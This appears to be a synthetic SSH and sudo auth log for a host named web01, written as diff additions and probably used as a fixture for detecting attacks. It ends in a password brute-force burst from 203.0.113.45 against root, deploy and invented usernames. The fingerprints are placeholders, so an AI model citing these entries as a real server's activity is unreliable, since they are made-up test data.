+Nov  3 10:26:28 web01 sshd[20898]: Accepted publickey for deploy from 10.0.4.21 port 47737 ssh2: RSA SHA256:abc435
+Nov  3 10:26:29 web01 sshd[20898]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 10:27:39 web01 CRON[7465]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:27:40 web01 CRON[13834]: pam_unix(cron:session): session closed for user root
+Nov  3 10:29:08 web01 systemd-logind[2109]: Removed session 166.
+Nov  3 10:29:33 web01 CRON[14977]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:29:34 web01 CRON[29949]: pam_unix(cron:session): session closed for user root
+Nov  3 10:29:51 web01 sshd[21466]: Accepted publickey for alice from 10.0.4.37 port 42755 ssh2: RSA SHA256:abc313
+Nov  3 10:29:52 web01 sshd[21466]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:30:19 web01 CRON[8674]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:30:20 web01 CRON[5355]: pam_unix(cron:session): session closed for user root
+Nov  3 10:30:55 web01 CRON[25509]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:30:56 web01 CRON[18647]: pam_unix(cron:session): session closed for user root
+Nov  3 10:31:38 web01 systemd-logind[10626]: Removed session 898.
+Nov  3 10:32:08 web01 sshd[9324]: Accepted publickey for bob from 10.0.4.37 port 64184 ssh2: RSA SHA256:abc366
+Nov  3 10:32:09 web01 sshd[9324]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:32:44 web01 CRON[6024]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:32:45 web01 CRON[10219]: pam_unix(cron:session): session closed for user root
+Nov  3 10:32:58 web01 systemd-logind[13978]: Removed session 434.
+Nov  3 10:33:15 web01 sshd[18246]: Accepted publickey for alice from 10.0.4.52 port 47581 ssh2: RSA SHA256:abc765
+Nov  3 10:33:16 web01 sshd[18246]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:34:21 web01 sshd[29928]: Failed password for alice from 10.0.4.21 port 40147 ssh2
+Nov  3 10:35:03 web01 systemd-logind[8631]: Removed session 141.
+Nov  3 10:35:17 web01 sshd[28129]: Accepted publickey for alice from 10.0.4.52 port 59110 ssh2: RSA SHA256:abc298
+Nov  3 10:35:18 web01 sshd[28129]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:36:40 web01 CRON[9517]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:36:41 web01 CRON[26395]: pam_unix(cron:session): session closed for user root
+Nov  3 10:38:02 web01 systemd-logind[24255]: Removed session 752.
+Nov  3 10:38:54 web01 sudo[12141]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 10:40:22 web01 sshd[2252]: Accepted publickey for alice from 10.0.4.37 port 59641 ssh2: RSA SHA256:abc849
+Nov  3 10:40:23 web01 sshd[2252]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:41:15 web01 systemd-logind[7066]: Removed session 518.
+Nov  3 10:41:24 web01 sudo[27059]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 10:42:21 web01 CRON[4322]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:42:22 web01 CRON[27078]: pam_unix(cron:session): session closed for user root
+Nov  3 10:43:48 web01 CRON[18498]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:43:49 web01 CRON[3986]: pam_unix(cron:session): session closed for user root
+Nov  3 10:44:46 web01 sshd[10283]: Failed password for bob from 10.0.4.52 port 48885 ssh2
+Nov  3 10:46:03 web01 sshd[29956]: Failed password for bob from 10.0.4.21 port 50235 ssh2
+Nov  3 10:46:54 web01 CRON[22118]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:46:55 web01 CRON[7461]: pam_unix(cron:session): session closed for user root
+Nov  3 10:47:00 web01 CRON[15226]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:47:01 web01 CRON[6130]: pam_unix(cron:session): session closed for user root
+Nov  3 10:48:19 web01 CRON[29928]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:48:20 web01 CRON[12951]: pam_unix(cron:session): session closed for user root
+Nov  3 10:48:26 web01 CRON[2693]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:48:27 web01 CRON[19073]: pam_unix(cron:session): session closed for user root
+Nov  3 10:49:36 web01 sshd[19771]: Accepted publickey for bob from 10.0.4.21 port 60388 ssh2: RSA SHA256:abc479
+Nov  3 10:49:37 web01 sshd[19771]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:49:50 web01 sshd[6302]: Accepted publickey for bob from 10.0.4.37 port 57077 ssh2: RSA SHA256:abc275
+Nov  3 10:49:51 web01 sshd[6302]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:50:01 web01 sshd[10883]: Accepted publickey for bob from 10.0.4.21 port 44150 ssh2: RSA SHA256:abc957
+Nov  3 10:50:02 web01 sshd[10883]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:51:24 web01 systemd-logind[21852]: Removed session 154.
+Nov  3 10:51:49 web01 CRON[21982]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:51:50 web01 CRON[26749]: pam_unix(cron:session): session closed for user root
+Nov  3 10:52:20 web01 systemd-logind[28170]: Removed session 729.
+Nov  3 10:52:30 web01 CRON[14098]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:52:31 web01 CRON[17970]: pam_unix(cron:session): session closed for user root
+Nov  3 10:53:00 web01 sshd[5897]: Accepted publickey for bob from 10.0.4.21 port 48095 ssh2: RSA SHA256:abc842
+Nov  3 10:53:01 web01 sshd[5897]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:53:47 web01 sshd[2249]: Accepted publickey for deploy from 10.0.4.52 port 61885 ssh2: RSA SHA256:abc958
+Nov  3 10:53:48 web01 sshd[2249]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 10:54:32 web01 sshd[19024]: Accepted publickey for deploy from 10.0.4.37 port 60546 ssh2: RSA SHA256:abc896
+Nov  3 10:54:33 web01 sshd[19024]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 10:55:09 web01 sudo[14950]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 10:56:18 web01 CRON[15363]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:56:19 web01 CRON[6857]: pam_unix(cron:session): session closed for user root
+Nov  3 10:57:43 web01 sshd[16246]: Accepted publickey for deploy from 10.0.4.37 port 47708 ssh2: RSA SHA256:abc557
+Nov  3 10:57:44 web01 sshd[16246]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 10:58:49 web01 systemd-logind[14118]: Removed session 929.
+Nov  3 10:59:50 web01 sshd[15109]: Accepted publickey for alice from 10.0.4.37 port 51971 ssh2: RSA SHA256:abc193
+Nov  3 10:59:51 web01 sshd[15109]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:00:01 web01 CRON[21854]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:00:02 web01 CRON[5268]: pam_unix(cron:session): session closed for user root
+Nov  3 11:00:17 web01 sshd[26481]: Accepted publickey for deploy from 10.0.4.37 port 63605 ssh2: RSA SHA256:abc623
+Nov  3 11:00:18 web01 sshd[26481]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:00:31 web01 sshd[22389]: Accepted publickey for deploy from 10.0.4.37 port 44462 ssh2: RSA SHA256:abc126
+Nov  3 11:00:32 web01 sshd[22389]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:00:51 web01 systemd-logind[7347]: Removed session 934.
+Nov  3 11:01:24 web01 sshd[27574]: Accepted publickey for bob from 10.0.4.37 port 45410 ssh2: RSA SHA256:abc802
+Nov  3 11:01:25 web01 sshd[27574]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 11:02:11 web01 sshd[25778]: Accepted publickey for bob from 10.0.4.52 port 48264 ssh2: RSA SHA256:abc262
+Nov  3 11:02:12 web01 sshd[25778]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 11:02:49 web01 systemd-logind[17456]: Removed session 247.
+Nov  3 11:03:27 web01 systemd-logind[21180]: Removed session 706.
+Nov  3 11:03:36 web01 CRON[7518]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:03:37 web01 CRON[6966]: pam_unix(cron:session): session closed for user root
+Nov  3 11:04:23 web01 CRON[13348]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:04:24 web01 CRON[6529]: pam_unix(cron:session): session closed for user root
+Nov  3 11:05:36 web01 systemd-logind[2591]: Removed session 886.
+Nov  3 11:06:52 web01 sudo[18086]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:08:05 web01 sudo[21636]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:08:58 web01 systemd-logind[13089]: Removed session 371.
+Nov  3 11:09:13 web01 sudo[15492]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:10:24 web01 sshd[2582]: Accepted publickey for deploy from 10.0.4.52 port 49711 ssh2: RSA SHA256:abc939
+Nov  3 11:10:25 web01 sshd[2582]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:10:30 web01 sshd[22748]: Accepted publickey for deploy from 10.0.4.52 port 50244 ssh2: RSA SHA256:abc850
+Nov  3 11:10:31 web01 sshd[22748]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:11:54 web01 systemd-logind[21500]: Removed session 397.
+Nov  3 11:12:05 web01 CRON[5326]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:12:06 web01 CRON[17003]: pam_unix(cron:session): session closed for user root
+Nov  3 11:13:23 web01 sshd[1730]: Accepted publickey for deploy from 10.0.4.21 port 41782 ssh2: RSA SHA256:abc102
+Nov  3 11:13:24 web01 sshd[1730]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:14:14 web01 CRON[18501]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:14:15 web01 CRON[8348]: pam_unix(cron:session): session closed for user root
+Nov  3 11:14:37 web01 CRON[7690]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:14:38 web01 CRON[13000]: pam_unix(cron:session): session closed for user root
+Nov  3 11:15:00 web01 sudo[1462]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:16:02 web01 systemd-logind[4139]: Removed session 252.
+Nov  3 11:16:40 web01 sshd[26629]: Accepted publickey for alice from 10.0.4.52 port 48839 ssh2: RSA SHA256:abc511
+Nov  3 11:16:41 web01 sshd[26629]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:17:57 web01 systemd-logind[12479]: Removed session 940.
+Nov  3 11:19:19 web01 sudo[17960]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:19:29 web01 systemd-logind[3016]: Removed session 100.
+Nov  3 11:20:04 web01 CRON[6217]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:20:05 web01 CRON[2912]: pam_unix(cron:session): session closed for user root
+Nov  3 11:21:20 web01 systemd-logind[22522]: Removed session 727.
+Nov  3 11:22:31 web01 systemd-logind[20925]: Removed session 304.
+Nov  3 11:23:29 web01 sudo[27652]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:23:42 web01 sudo[10839]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:24:55 web01 sudo[1208]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:25:59 web01 CRON[3637]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:26:00 web01 CRON[25305]: pam_unix(cron:session): session closed for user root
+Nov  3 11:26:38 web01 sshd[8611]: Failed password for alice from 10.0.4.21 port 43449 ssh2
+Nov  3 11:27:16 web01 sudo[24320]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:28:27 web01 sshd[23257]: Accepted publickey for deploy from 10.0.4.52 port 54288 ssh2: RSA SHA256:abc802
+Nov  3 11:28:28 web01 sshd[23257]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:28:43 web01 systemd-logind[29837]: Removed session 322.
+Nov  3 11:29:18 web01 CRON[28581]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:29:19 web01 CRON[25375]: pam_unix(cron:session): session closed for user root
+Nov  3 11:30:06 web01 sshd[11710]: Accepted publickey for alice from 10.0.4.52 port 46289 ssh2: RSA SHA256:abc498
+Nov  3 11:30:07 web01 sshd[11710]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:31:37 web01 sudo[28574]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:32:49 web01 systemd-logind[23859]: Removed session 959.
+Nov  3 11:33:33 web01 sshd[24744]: Accepted publickey for alice from 10.0.4.37 port 47662 ssh2: RSA SHA256:abc684
+Nov  3 11:33:34 web01 sshd[24744]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:33:48 web01 systemd-logind[19520]: Removed session 699.
+Nov  3 11:34:07 web01 systemd-logind[4495]: Removed session 127.
+Nov  3 11:34:30 web01 sudo[23961]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:34:40 web01 sshd[23695]: Accepted publickey for alice from 10.0.4.21 port 61087 ssh2: RSA SHA256:abc749
+Nov  3 11:34:41 web01 sshd[23695]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:36:01 web01 sshd[25961]: Failed password for deploy from 10.0.4.21 port 42154 ssh2
+Nov  3 11:36:14 web01 CRON[29826]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:36:15 web01 CRON[29435]: pam_unix(cron:session): session closed for user root
+Nov  3 11:36:51 web01 systemd-logind[7741]: Removed session 209.
+Nov  3 11:37:07 web01 sshd[28777]: Accepted publickey for alice from 10.0.4.21 port 64699 ssh2: RSA SHA256:abc749
+Nov  3 11:37:08 web01 sshd[28777]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:38:14 web01 systemd-logind[4272]: Removed session 394.
+Nov  3 11:39:13 web01 sshd[10648]: Accepted publickey for deploy from 10.0.4.21 port 50457 ssh2: RSA SHA256:abc444
+Nov  3 11:39:14 web01 sshd[10648]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:40:06 web01 sshd[10260]: Accepted publickey for bob from 10.0.4.37 port 41586 ssh2: RSA SHA256:abc832
+Nov  3 11:40:07 web01 sshd[10260]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 11:40:48 web01 systemd-logind[21259]: Removed session 587.
+Nov  3 11:41:59 web01 systemd-logind[26330]: Removed session 546.
+Nov  3 11:42:31 web01 sshd[2576]: Accepted publickey for bob from 10.0.4.52 port 57625 ssh2: RSA SHA256:abc679
+Nov  3 11:42:32 web01 sshd[2576]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 11:42:58 web01 sshd[15288]: Failed password for alice from 10.0.4.52 port 49408 ssh2
+Nov  3 11:43:03 web01 sshd[25975]: Accepted publickey for alice from 10.0.4.37 port 64592 ssh2: RSA SHA256:abc155
+Nov  3 11:43:04 web01 sshd[25975]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:44:24 web01 sshd[23780]: Accepted publickey for alice from 10.0.4.37 port 46046 ssh2: RSA SHA256:abc606
+Nov  3 11:44:25 web01 sshd[23780]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:44:57 web01 sshd[19940]: Accepted publickey for deploy from 10.0.4.37 port 45206 ssh2: RSA SHA256:abc390
+Nov  3 11:44:58 web01 sshd[19940]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:45:17 web01 systemd-logind[21857]: Removed session 269.
+Nov  3 11:45:35 web01 systemd-logind[21576]: Removed session 674.
+Nov  3 11:46:34 web01 sshd[13930]: Accepted publickey for alice from 10.0.4.37 port 64419 ssh2: RSA SHA256:abc188
+Nov  3 11:46:35 web01 sshd[13930]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:47:18 web01 systemd-logind[9624]: Removed session 311.
+Nov  3 11:47:44 web01 CRON[13429]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:47:45 web01 CRON[29966]: pam_unix(cron:session): session closed for user root
+Nov  3 11:48:58 web01 sudo[20467]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 11:49:47 web01 systemd-logind[20057]: Removed session 134.
+Nov  3 11:50:33 web01 sshd[22695]: Accepted publickey for alice from 10.0.4.37 port 58144 ssh2: RSA SHA256:abc859
+Nov  3 11:50:34 web01 sshd[22695]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 11:51:08 web01 sshd[26343]: Accepted publickey for bob from 10.0.4.52 port 48428 ssh2: RSA SHA256:abc693
+Nov  3 11:51:09 web01 sshd[26343]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 11:51:11 web01 sshd[22060]: Failed password for invalid user admin from 203.0.113.45 port 50946 ssh2
+Nov  3 11:51:14 web01 sshd[7277]: Failed password for deploy from 203.0.113.45 port 47796 ssh2
+Nov  3 11:51:17 web01 sshd[28083]: Failed password for invalid user test from 203.0.113.45 port 49879 ssh2
+Nov  3 11:51:20 web01 sshd[6111]: Failed password for invalid user ubuntu from 203.0.113.45 port 45065 ssh2
+Nov  3 11:51:22 web01 sshd[20755]: Failed password for invalid user admin from 203.0.113.45 port 63696 ssh2
+Nov  3 11:51:23 web01 sshd[8740]: Failed password for invalid user ubuntu from 203.0.113.45 port 51423 ssh2
+Nov  3 11:51:25 web01 sshd[24879]: Failed password for invalid user test from 203.0.113.45 port 46202 ssh2
+Nov  3 11:51:28 web01 sshd[4330]: Failed password for root from 203.0.113.45 port 45393 ssh2
+Nov  3 11:51:29 web01 sshd[5860]: Failed password for invalid user admin from 203.0.113.45 port 52590 ssh2
+Nov  3 11:51:31 web01 sshd[15251]: Failed password for invalid user test from 203.0.113.45 port 64028 ssh2
+Nov  3 11:51:32 web01 sshd[21905]: Failed password for invalid user test from 203.0.113.45 port 46428 ssh2
+Nov  3 11:51:33 web01 sshd[13725]: Failed password for root from 203.0.113.45 port 49201 ssh2
+Nov  3 11:51:34 web01 sshd[14075]: Failed password for invalid user oracle from 203.0.113.45 port 41111 ssh2
+Nov  3 11:51:35 web01 sshd[17399]: Failed password for invalid user oracle from 203.0.113.45 port 62722 ssh2
+Nov  3 11:51:37 web01 sshd[1724]: Failed password for deploy from 203.0.113.45 port 49706 ssh2
+Nov  3 11:51:40 web01 sshd[25190]: Failed password for invalid user admin from 203.0.113.45 port 48428 ssh2
+Nov  3 11:51:43 web01 sshd[8939]: Failed password for invalid user oracle from 203.0.113.45 port 40180 ssh2
+Nov  3 11:51:46 web01 sshd[20248]: Failed password for invalid user oracle from 203.0.113.45 port 62975 ssh2
+Nov  3 11:51:48 web01 sshd[28721]: Failed password for deploy from 203.0.113.45 port 61207 ssh2
+Nov  3 11:51:51 web01 sshd[22380]: Failed password for invalid user admin from 203.0.113.45 port 61885 ssh2
+Nov  3 11:51:54 web01 sshd[28932]: Failed password for deploy from 203.0.113.45 port 62940 ssh2
+Nov  3 11:51:55 web01 sshd[22021]: Failed password for invalid user admin from 203.0.113.45 port 62269 ssh2
+Nov  3 11:51:57 web01 sshd[11256]: Failed password for root from 203.0.113.45 port 54873 ssh2
+Nov  3 11:52:00 web01 sshd[4206]: Failed password for invalid user test from 203.0.113.45 port 60587 ssh2
+Nov  3 11:52:02 web01 sshd[24368]: Failed password for invalid user oracle from 203.0.113.45 port 47942 ssh2
+Nov  3 11:52:03 web01 sshd[9193]: Failed password for deploy from 203.0.113.45 port 60631 ssh2
+Nov  3 11:52:05 web01 sshd[1644]: Failed password for invalid user oracle from 203.0.113.45 port 55818 ssh2
+Nov  3 11:52:08 web01 sshd[23126]: Failed password for invalid user ubuntu from 203.0.113.45 port 53413 ssh2
+Nov  3 11:52:11 web01 sshd[11749]: Failed password for deploy from 203.0.113.45 port 45998 ssh2
+Nov  3 11:52:13 web01 sshd[4485]: Failed password for root from 203.0.113.45 port 52737 ssh2
+Nov  3 11:52:16 web01 sshd[8139]: Failed password for root from 203.0.113.45 port 48232 ssh2
+Nov  3 11:52:17 web01 sshd[18013]: Failed password for invalid user admin from 203.0.113.45 port 63468 ssh2
+Nov  3 11:52:20 web01 sshd[15967]: Failed password for invalid user test from 203.0.113.45 port 43312 ssh2
+Nov  3 11:52:23 web01 sshd[16588]: Failed password for invalid user ubuntu from 203.0.113.45 port 46716 ssh2
+Nov  3 11:52:26 web01 sshd[26970]: Failed password for invalid user ubuntu from 203.0.113.45 port 40527 ssh2
+Nov  3 11:52:28 web01 sshd[14446]: Failed password for invalid user test from 203.0.113.45 port 57094 ssh2
+Nov  3 11:52:29 web01 sshd[23425]: Failed password for deploy from 203.0.113.45 port 54972 ssh2
+Nov  3 11:52:32 web01 sshd[25992]: Failed password for invalid user admin from 203.0.113.45 port 52861 ssh2
+Nov  3 11:52:35 web01 sshd[12648]: Failed password for root from 203.0.113.45 port 63891 ssh2
+Nov  3 11:52:37 web01 sshd[9990]: Failed password for deploy from 203.0.113.45 port 41855 ssh2
+Nov  3 11:52:38 web01 sshd[1436]: Failed password for invalid user oracle from 203.0.113.45 port 53096 ssh2
+Nov  3 11:52:40 web01 sshd[21596]: Failed password for root from 203.0.113.45 port 53716 ssh2
+Nov  3 11:52:42 web01 sshd[20011]: Failed password for deploy from 203.0.113.45 port 62114 ssh2
+Nov  3 11:52:43 web01 sshd[10944]: Failed password for invalid user test from 203.0.113.45 port 43580 ssh2
+Nov  3 11:52:46 web01 sshd[8173]: Failed password for deploy from 203.0.113.45 port 53122 ssh2
+Nov  3 11:52:47 web01 sshd[6391]: Failed password for invalid user oracle from 203.0.113.45 port 55142 ssh2
+Nov  3 11:52:50 web01 sshd[7329]: Failed password for invalid user admin from 203.0.113.45 port 42257 ssh2
+Nov  3 11:52:53 web01 sshd[24616]: Failed password for invalid user oracle from 203.0.113.45 port 61043 ssh2
+Nov  3 11:52:55 web01 sshd[22824]: Failed password for invalid user admin from 203.0.113.45 port 44792 ssh2
+Nov  3 11:52:57 web01 sshd[10645]: Failed password for deploy from 203.0.113.45 port 53542 ssh2
+Nov  3 11:52:58 web01 sshd[26554]: Failed password for invalid user ubuntu from 203.0.113.45 port 61286 ssh2
+Nov  3 11:52:59 web01 sshd[9762]: Failed password for invalid user oracle from 203.0.113.45 port 51624 ssh2
+Nov  3 11:53:02 web01 sshd[9308]: Failed password for deploy from 203.0.113.45 port 52325 ssh2
+Nov  3 11:53:03 web01 sshd[16780]: Failed password for invalid user oracle from 203.0.113.45 port 62243 ssh2
+Nov  3 11:53:05 web01 sshd[12730]: Failed password for root from 203.0.113.45 port 63651 ssh2
+Nov  3 11:53:07 web01 sshd[11496]: Failed password for invalid user admin from 203.0.113.45 port 61443 ssh2
+Nov  3 11:53:09 web01 sshd[21426]: Failed password for invalid user oracle from 203.0.113.45 port 55889 ssh2
+Nov  3 11:53:12 web01 sshd[12876]: Failed password for deploy from 203.0.113.45 port 42799 ssh2
+Nov  3 11:53:14 web01 sshd[2869]: Failed password for invalid user admin from 203.0.113.45 port 49934 ssh2
+Nov  3 11:53:16 web01 sshd[26691]: Failed password for root from 203.0.113.45 port 58500 ssh2
+Nov  3 11:53:18 web01 sshd[21747]: Failed password for invalid user admin from 203.0.113.45 port 57388 ssh2
+Nov  3 11:53:21 web01 sshd[1376]: Failed password for invalid user ubuntu from 203.0.113.45 port 40491 ssh2
+Nov  3 11:53:24 web01 sshd[10600]: Failed password for invalid user admin from 203.0.113.45 port 42359 ssh2
+Nov  3 11:53:25 web01 sshd[19955]: Failed password for invalid user test from 203.0.113.45 port 59929 ssh2
+Nov  3 11:53:26 web01 sshd[26437]: Failed password for invalid user admin from 203.0.113.45 port 47655 ssh2
+Nov  3 11:53:27 web01 sshd[7833]: Failed password for invalid user oracle from 203.0.113.45 port 51352 ssh2
+Nov  3 11:53:28 web01 sshd[20972]: Failed password for invalid user oracle from 203.0.113.45 port 57515 ssh2
+Nov  3 11:53:29 web01 sshd[22904]: Failed password for deploy from 203.0.113.45 port 59934 ssh2
+Nov  3 11:53:31 web01 sshd[7467]: Failed password for invalid user ubuntu from 203.0.113.45 port 60859 ssh2
+Nov  3 11:53:32 web01 sshd[18393]: Failed password for invalid user oracle from 203.0.113.45 port 62701 ssh2
+Nov  3 11:53:34 web01 sshd[22994]: Failed password for root from 203.0.113.45 port 64310 ssh2
+Nov  3 11:53:35 web01 sshd[9666]: Failed password for root from 203.0.113.45 port 58188 ssh2
+Nov  3 11:53:36 web01 sshd[16507]: Failed password for invalid user oracle from 203.0.113.45 port 47673 ssh2
+Nov  3 11:53:37 web01 sshd[16871]: Failed password for invalid user oracle from 203.0.113.45 port 58258 ssh2
+Nov  3 11:53:40 web01 sshd[17101]: Failed password for invalid user oracle from 203.0.113.45 port 44732 ssh2
+Nov  3 11:53:41 web01 sshd[18679]: Failed password for invalid user admin from 203.0.113.45 port 56324 ssh2
+Nov  3 11:53:42 web01 sshd[6254]: Failed password for invalid user ubuntu from 203.0.113.45 port 64071 ssh2
+Nov  3 11:53:45 web01 sshd[19434]: Failed password for invalid user test from 203.0.113.45 port 55334 ssh2
+Nov  3 11:53:47 web01 sshd[28543]: Failed password for invalid user oracle from 203.0.113.45 port 61800 ssh2
+Nov  3 11:53:49 web01 sshd[14723]: Failed password for invalid user oracle from 203.0.113.45 port 52286 ssh2
+Nov  3 11:53:50 web01 sshd[21874]: Failed password for deploy from 203.0.113.45 port 42470 ssh2
+Nov  3 11:53:53 web01 sshd[1934]: Failed password for invalid user test from 203.0.113.45 port 60844 ssh2
+Nov  3 11:53:54 web01 sshd[23367]: Failed password for root from 203.0.113.45 port 59977 ssh2
+Nov  3 11:53:55 web01 sshd[17732]: Failed password for deploy from 203.0.113.45 port 50828 ssh2
+Nov  3 11:53:56 web01 sshd[2110]: Failed password for invalid user oracle from 203.0.113.45 port 55881 ssh2
+Nov  3 11:53:58 web01 sshd[21489]: Failed password for invalid user admin from 203.0.113.45 port 63533 ssh2
+Nov  3 11:53:59 web01 sshd[29235]: Failed password for invalid user admin from 203.0.113.45 port 51095 ssh2
+Nov  3 11:54:01 web01 sshd[16549]: Failed password for deploy from 203.0.113.45 port 51998 ssh2
+Nov  3 11:54:02 web01 sshd[10311]: Failed password for invalid user ubuntu from 203.0.113.45 port 58157 ssh2
+Nov  3 11:54:04 web01 sshd[9243]: Failed password for invalid user oracle from 203.0.113.45 port 51205 ssh2
+Nov  3 11:54:06 web01 sshd[10597]: Failed password for invalid user ubuntu from 203.0.113.45 port 41727 ssh2
+Nov  3 11:54:08 web01 sshd[11935]: Failed password for invalid user test from 203.0.113.45 port 56178 ssh2
+Nov  3 11:54:11 web01 sshd[12298]: Failed password for invalid user ubuntu from 203.0.113.45 port 48902 ssh2
+Nov  3 11:54:13 web01 sshd[26950]: Failed password for invalid user admin from 203.0.113.45 port 61448 ssh2
+Nov  3 11:54:14 web01 sshd[11390]: Failed password for root from 203.0.113.45 port 50842 ssh2
+Nov  3 11:54:15 web01 sshd[20216]: Failed password for deploy from 203.0.113.45 port 49804 ssh2
+Nov  3 11:54:16 web01 sshd[14070]: Failed password for deploy from 203.0.113.45 port 42869 ssh2
+Nov  3 11:54:18 web01 sshd[18871]: Failed password for deploy from 203.0.113.45 port 58163 ssh2
+Nov  3 11:54:20 web01 sshd[10843]: Failed password for invalid user ubuntu from 203.0.113.45 port 41628 ssh2
+Nov  3 11:54:21 web01 sshd[7223]: Failed password for root from 203.0.113.45 port 40203 ssh2
+Nov  3 11:54:24 web01 sshd[2970]: Failed password for invalid user oracle from 203.0.113.45 port 59945 ssh2
+Nov  3 11:54:27 web01 sshd[13322]: Failed password for invalid user ubuntu from 203.0.113.45 port 57814 ssh2
+Nov  3 11:54:30 web01 sshd[23075]: Failed password for invalid user ubuntu from 203.0.113.45 port 44818 ssh2
+Nov  3 11:54:33 web01 sshd[29715]: Failed password for deploy from 203.0.113.45 port 62581 ssh2
+Nov  3 11:54:34 web01 sshd[2293]: Failed password for deploy from 203.0.113.45 port 42719 ssh2
+Nov  3 11:54:36 web01 sshd[21489]: Failed password for deploy from 203.0.113.45 port 60761 ssh2
